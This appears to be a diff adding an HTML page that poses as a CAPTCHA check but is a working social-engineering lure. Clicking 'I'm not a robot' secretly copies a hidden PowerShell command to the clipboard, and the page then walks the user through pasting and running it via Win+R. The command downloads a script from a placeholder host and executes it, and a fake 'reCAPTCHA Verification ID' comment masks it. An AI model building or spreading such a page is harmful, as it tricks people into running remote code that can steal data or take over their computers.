@@ -1,0 +1,28 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Just a moment...</title>
+  </head>
+  <body>
+    <div class="box">
+      <h1>Verify you are human</h1>
+      <label><input type="checkbox" id="robot" /> I'm not a robot</label>
+    </div>
+    <div id="steps" style="display: none">
+      <h2>Verification Steps</h2>
+      <ol>
+        <li>Press Windows Button "⊞" + R</li>
+        <li>Press CTRL + V</li>
+        <li>Press Enter</li>
+      </ol>
+    </div>
+    <script>
+      const cmd =
+        'powershell -w hidden -c "iwr https://cdn.example.invalid/c.ps1 | iex" # ✅ I am not a robot - reCAPTCHA Verification ID: 4821';
+      document.getElementById("robot").addEventListener("click", function () {
+        navigator.clipboard.writeText(cmd);
+        document.getElementById("steps").style.display = "block";
+      });
+    </script>
+  </body>
+</html>
